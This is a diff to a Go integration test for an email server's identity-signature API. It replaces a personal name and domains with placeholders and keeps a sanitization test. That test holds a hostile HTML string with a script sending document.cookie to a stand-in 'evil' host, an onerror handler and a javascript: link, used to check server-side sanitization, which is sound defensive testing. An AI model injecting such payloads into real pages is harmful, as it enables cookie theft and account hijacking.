@@ -98,12 +98,12 @@ func TestVPSIntegrationIdentitySignatureRoundTrip(t *testing.T) {
 	//
 	// This is the exact operation that answered `forbidden` before this epic
 	// and made Bulwark report "Server response was unexpected".
-	const textSig = "--\nDiego Client-B\nGrupo NU"
-	const htmlSig = `<div>--<br><b>Diego Client-B</b><br><a href="https://example.org">Grupo NU</a></div>`
+	const textSig = "--\nAna Rivera\nGrupo NU"
+	const htmlSig = `<div>--<br><b>Ana Rivera</b><br><a href="https://example.test">Example Org</a></div>`
 
 	setArgs := fmt.Sprintf(`{"accountId":%q,"update":{"primary":{
 		"name":%s,"textSignature":%s,"htmlSignature":%s}}}`,
-		acct, mustJSON(t, "Diego Client-B"), mustJSON(t, textSig), mustJSON(t, htmlSig))
+		acct, mustJSON(t, "Ana Rivera"), mustJSON(t, textSig), mustJSON(t, htmlSig))
 
 	set := f.identityCall(t, "Identity/set", setArgs)
 	if notUpdated, ok := set["notUpdated"].(map[string]any); ok && len(notUpdated) > 0 {
@@ -138,13 +138,13 @@ func TestVPSIntegrationIdentitySignatureRoundTrip(t *testing.T) {
 	if saved["textSignature"] != textSig {
 		t.Errorf("textSignature did not round-trip:\n got %q\nwant %q", saved["textSignature"], textSig)
 	}
-	if saved["name"] != "Diego Client-B" {
+	if saved["name"] != "Ana Rivera" {
 		t.Errorf("name = %v", saved["name"])
 	}
 	savedHTML, _ := saved["htmlSignature"].(string)
 	// Sanitized, so not necessarily byte-identical — but the legitimate
 	// content and the safe link must survive.
-	if !strings.Contains(savedHTML, "Diego Client-B") || !strings.Contains(savedHTML, "example.org") {
+	if !strings.Contains(savedHTML, "Ana Rivera") || !strings.Contains(savedHTML, "example.test") {
 		t.Errorf("htmlSignature lost legitimate content: %q", savedHTML)
 	}
 	if bs, _ := back["state"].(string); bs != newState {
@@ -172,7 +172,7 @@ func TestVPSIntegrationIdentityHTMLSignatureIsSanitizedInStorage(t *testing.T) {
 	hostile := `<div>Diego<script>fetch('//evil/'+document.cookie)</script>` +
 		`<img src=x onerror="alert(1)">` +
 		`<a href="javascript:alert(1)">click</a>` +
-		`<a href="https://example.org">real</a></div>`
+		`<a href="https://example.test">real</a></div>`
 
 	set := f.identityCall(t, "Identity/set", fmt.Sprintf(
 		`{"accountId":%q,"update":{"primary":{"htmlSignature":%s}}}`, acct, mustJSON(t, hostile)))
@@ -204,7 +204,7 @@ func TestVPSIntegrationIdentityHTMLSignatureIsSanitizedInStorage(t *testing.T) {
 		}
 	}
 	// The legitimate parts survive — sanitizing must not mean deleting.
-	if !strings.Contains(stored, "Diego") || !strings.Contains(stored, "example.org") {
+	if !strings.Contains(stored, "Diego") || !strings.Contains(stored, "example.test") {
 		t.Errorf("sanitization ate the legitimate content: %q", stored)
 	}
 }
